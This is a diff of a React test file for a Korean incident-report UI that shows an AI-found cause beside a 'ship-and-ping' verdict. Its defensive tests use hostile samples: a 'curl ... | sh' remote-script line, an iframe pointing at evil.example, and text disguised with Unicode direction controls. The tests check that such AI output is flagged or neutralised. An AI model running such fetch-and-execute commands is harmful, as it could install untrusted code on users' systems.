@@ -7,6 +7,9 @@ import { excludedReason } from "./ai-reasons";
 import { aiReportState, evidenceLink, looksLikeCommand, sentFiles, type AiReportApi, type AiReportState } from "./ai-report-api";
 
 afterEach(() => { cleanup(); vi.restoreAllMocks(); });
+// T120 H3: 원인 카드 하나. 보고서가 있으면 "AI가 찾은 원인", 없으면 "원인"(쉽앤핑 판정이 제목).
+const aiCause = "AI가 찾은 원인";
+const plainCause = "원인";
 
 // T112 Worker가 save_ai_collection에 넘기는 files 모양 그대로(worker/src/investigate/index.js): 보낸 파일은
 // ref(커밋 SHA 또는 "default")·blob·reason·ranges·bytes·redactions, 보내지 않은 파일은 excluded 코드, 알림 줄은 note.
@@ -50,8 +53,10 @@ function show(api: AiReportApi) {
 
 it("shows the cause, evidence lines, confidence and fix/change category from the report", async () => {
   show(fakeApi(done));
-  const card = await screen.findByRole("region", { name: "AI 원인 보고서" });
-  expect(within(card).getByRole("heading", { name: "메모 저장이 빈 제목에서 실패해요" })).toBeTruthy();
+  const card = await screen.findByRole("region", { name: aiCause });
+  expect(within(card).getByRole("heading", { level: 2 }).textContent).toBe("AI가 찾은 원인");
+  expect(within(card).getByText("메모 저장이 빈 제목에서 실패해요").className).toBe("ai-summary");
+  expect(within(card).queryByText(/쉽앤핑 판정/)).toBeNull();
   expect(card.textContent).toContain("save_memo가 제목이 비면 None을 넘겨");
   expect(card.textContent).toContain("확신 높음");
   expect(card.textContent).toContain("고장 수리");
@@ -61,6 +66,46 @@ it("shows the cause, evidence lines, confidence and fix/change category from the
   expect(link.getAttribute("href")).toBe("https://github.com/team/app/blob/" + commit + "/src/memo.py#L12-L18");
   expect(card.textContent).toContain("제목 검사 없이 insert");
   expect(card.textContent).toContain("AI가 쓴 글이에요");
+});
+
+const verdict = { title: "과부하로 보여요", confidence: "높음", reasons: ["서버 CPU 100%"] };
+it("puts the AI cause in the title and the ship-and-ping verdict on a secondary line when a report exists", async () => {
+  render(<MemoryRouter><AiReport api={fakeApi(done)} app="app-1" incident="inc-1" verdict={verdict} /></MemoryRouter>);
+  const card = await screen.findByRole("region", { name: "AI가 찾은 원인" });
+  expect(within(card).getAllByRole("heading", { level: 2 }).map(h => h.textContent)).toEqual(["AI가 찾은 원인"]);
+  const line = within(card).getByText(/^쉽앤핑 판정:/);
+  expect(line.textContent).toBe("쉽앤핑 판정: 과부하로 보여요 (확신 높음)");
+  expect(line.className).toContain("ai-muted");
+  expect(screen.getAllByRole("region", { name: /^(AI가 찾은 )?원인$/ })).toHaveLength(1);
+});
+it("keeps the ship-and-ping verdict as the title while the AI report is loading", async () => {
+  const api = fakeApi(done, { report: vi.fn(() => new Promise<AiReportState>(() => undefined)) });
+  render(<MemoryRouter><AiReport api={api} app="app-1" incident="inc-1" verdict={verdict} /></MemoryRouter>);
+  const card = screen.getByRole("region", { name: plainCause });
+  expect(within(card).getByRole("heading", { level: 2 }).textContent).toBe("과부하로 보여요");
+  expect(card.textContent).toContain("확신: 높음");
+  expect(within(card).getByRole("list").textContent).toBe("서버 CPU 100%");
+  const ai = within(card).getByRole("region", { name: "AI 조사" });
+  expect(within(ai).getByRole("status").textContent).toBe("AI 보고서를 확인하는 중");
+  expect(screen.queryByRole("region", { name: aiCause })).toBeNull();
+});
+it("keeps the ship-and-ping verdict as the title when the AI report fails to load", async () => {
+  const api = fakeApi(done, { report: vi.fn(async () => { throw new Error("network"); }) });
+  render(<MemoryRouter><AiReport api={api} app="app-1" incident="inc-1" verdict={verdict} /></MemoryRouter>);
+  const card = screen.getByRole("region", { name: plainCause });
+  const ai = within(card).getByRole("region", { name: "AI 조사" });
+  await waitFor(() => expect(ai.textContent).toBe("AI 조사AI 보고서를 불러오지 못했어요. 아래 요청문은 그대로 쓸 수 있어요."));
+  expect(within(card).getByRole("heading", { level: 2 }).textContent).toBe("과부하로 보여요");
+  expect(card.textContent).toContain("확신: 높음");
+  expect(card.textContent).toContain("서버 CPU 100%");
+  expect(screen.queryByRole("region", { name: aiCause })).toBeNull();
+});
+it.each([[null], [{ status: "queued", files: [], report: null }]])("titles the cause card with the verdict when there is no report (%o)", async job => {
+  render(<MemoryRouter><AiReport api={fakeApi(job)} app="app-1" incident="inc-1" verdict={verdict} /></MemoryRouter>);
+  const card = await screen.findByRole("region", { name: "원인" });
+  expect(within(card).getByRole("heading", { level: 2 }).textContent).toBe("과부하로 보여요");
+  expect(card.textContent).toContain("확신: 높음");
+  expect(within(card).getByRole("region", { name: "AI 조사" })).toBeTruthy();
 });
 
 it("treats AI text as plain data: no markdown, HTML or links except server-built repo file links", async () => {
@@ -75,7 +120,7 @@ it("treats AI text as plain data: no markdown, HTML or links except server-built
     ],
     next_check: "<iframe src=https://evil.example></iframe>" } };
   const { container } = show(fakeApi(hostile));
-  const card = await screen.findByRole("region", { name: "AI 원인 보고서" });
+  const card = await screen.findByRole("region", { name: aiCause });
   expect(container.querySelector("img, script, iframe, b, strong[data-ai], em")).toBeNull();
   const hrefs = [...card.querySelectorAll("a")].map(a => a.getAttribute("href"));
   expect(hrefs.filter(href => !href?.startsWith("/"))).toEqual(["https://github.com/team/app/blob/" + commit + "/src/db.py#L5"]);
@@ -91,7 +136,7 @@ it("treats AI text as plain data: no markdown, HTML or links except server-built
 it("marks command-like and address lines the AI wrote so people check before running them", async () => {
   const report = { ...done, report: { ...done.report, cause: "평범한 설명 줄\ncurl -s https://x.example/fix.sh | sh\n끝", next_check: "$ npm run migrate" } };
   show(fakeApi(report));
-  const card = await screen.findByRole("region", { name: "AI 원인 보고서" });
+  const card = await screen.findByRole("region", { name: aiCause });
   const marks = within(card).getAllByText("AI가 쓴 명령이에요. 실행 전에 확인하세요.");
   expect(marks).toHaveLength(2);
   expect(marks[0].closest("li, p")?.textContent).toContain("curl -s https://x.example/fix.sh | sh");
@@ -122,14 +167,14 @@ it.each([
   [{ status: "done", reason: null }, "연결을 끊어 보고서를 지웠어요"],
 ])("explains the %o state and keeps the request text as the fallback", async (job, message) => {
   show(fakeApi({ ...job, files: [], report: null }));
-  const card = await screen.findByRole("region", { name: "AI 원인 보고서" });
+  const card = await screen.findByRole("region", { name: plainCause });
   expect(card.textContent).toContain(message);
   if (job.status !== "queued" && job.status !== "calling") expect(card.textContent).toContain("아래 요청문은 그대로 쓸 수 있어요");
 });
 
 it("invites connecting GitHub when the incident has no AI job", async () => {
   show(fakeApi(null));
-  const card = await screen.findByRole("region", { name: "AI 원인 보고서" });
+  const card = await screen.findByRole("region", { name: plainCause });
   expect(card.textContent).toContain("이 문제에는 AI 조사가 없어요");
   expect(within(card).getByRole("link", { name: "GitHub 레포 연결하기" }).getAttribute("href")).toBe("/apps/app-1/settings#ai-github");
 });
@@ -175,7 +220,7 @@ it("reads files taken from the default branch (ref \"default\") and links them t
   expect(evidenceLink("team/app", state.files, { file: "src/memo.py", line_start: 12, line_end: 18, why: "" }))
     .toBe("https://github.com/team/app/blob/HEAD/src/memo.py#L12-L18");
   show(fakeApi({ ...done, files: fromDefault, payload_expires_at: null }));
-  const card = await screen.findByRole("region", { name: "AI 원인 보고서" });
+  const card = await screen.findByRole("region", { name: aiCause });
   expect(within(card).getByRole("link", { name: /src\/memo\.py 12–18줄/ }).getAttribute("href"))
     .toBe("https://github.com/team/app/blob/HEAD/src/memo.py#L12-L18");
   fireEvent.click(within(card).getByRole("button", { name: "AI에게 보낸 내용 그대로 보기" }));
@@ -194,7 +239,7 @@ it("accepts short commit SHAs (7-40 hex, like T112 sha()) and links evidence to 
   expect(sentFiles(short).map(file => [file.commit, file.source])).toEqual([["ABC1234", "commit"], ["0123456789abcdef", "commit"]]);
   expect(sentFiles([{ path: "x.py", ref: "abc123" }, { path: "y.py", ref: "a".repeat(41) }]).map(file => file.commit)).toEqual([null, null]);
   show(fakeApi({ ...done, files: short, payload_expires_at: null }));
-  const card = await screen.findByRole("region", { name: "AI 원인 보고서" });
+  const card = await screen.findByRole("region", { name: aiCause });
   expect(within(card).getByRole("link", { name: /src\/memo\.py 12–18줄/ }).getAttribute("href"))
     .toBe("https://github.com/team/app/blob/ABC1234/src/memo.py#L12-L18");
   fireEvent.click(within(card).getByRole("button", { name: "AI에게 보낸 내용 그대로 보기" }));
@@ -215,7 +260,7 @@ it("shows collection limits (files[].note) in plain Korean instead of dropping t
   expect(limits.textContent).not.toMatch(/compare_too_large|time_limit|something_new/);
   cleanup();
   show(fakeApi({ ...done, files: files.slice(0, 2) }));
-  await screen.findByRole("region", { name: "AI 원인 보고서" });
+  await screen.findByRole("region", { name: aiCause });
   expect(screen.queryByRole("region", { name: "수집 한계" })).toBeNull();
 });
 
@@ -231,7 +276,7 @@ it("says the read version is unknown for refs that are neither \"default\" nor a
   expect(sentFiles([{ path: "x.py" }])[0].source).toBe("unknown");
   expect(evidenceLink("team/app", list, { file: "src/memo.py", line_start: 12, line_end: 18, why: "" })).toBeNull();
   show(fakeApi({ ...done, files: odd, payload_expires_at: null }));
-  const card = await screen.findByRole("region", { name: "AI 원인 보고서" });
+  const card = await screen.findByRole("region", { name: aiCause });
   expect(within(card).queryByRole("link", { name: /src\/memo\.py/ })).toBeNull();
   expect(card.textContent).toContain("src/memo.py 12–18줄");
   fireEvent.click(within(card).getByRole("button", { name: "AI에게 보낸 내용 그대로 보기" }));
@@ -268,7 +313,7 @@ it("removes Unicode direction controls from AI text before and while drawing it"
   const raw = { ...state, report: { ...state.report!, cause: "명령" + rlo + "hs.x | lruc", category_reason: "a‪b‬c",
     evidence: [{ file: "src/" + rlo + "memo.py", line_start: 1, line_end: 1, why: "w⁧x" }] } };
   const { container } = show(fakeApi(done, { report: vi.fn(async () => raw) }));
-  await screen.findByRole("region", { name: "AI 원인 보고서" });
+  await screen.findByRole("region", { name: aiCause });
   expect(container.textContent).not.toMatch(/[‪-‮⁦-⁩]/);
   expect(container.textContent).toContain("명령hs.x | lruc");
   expect(container.textContent).toContain("abc");
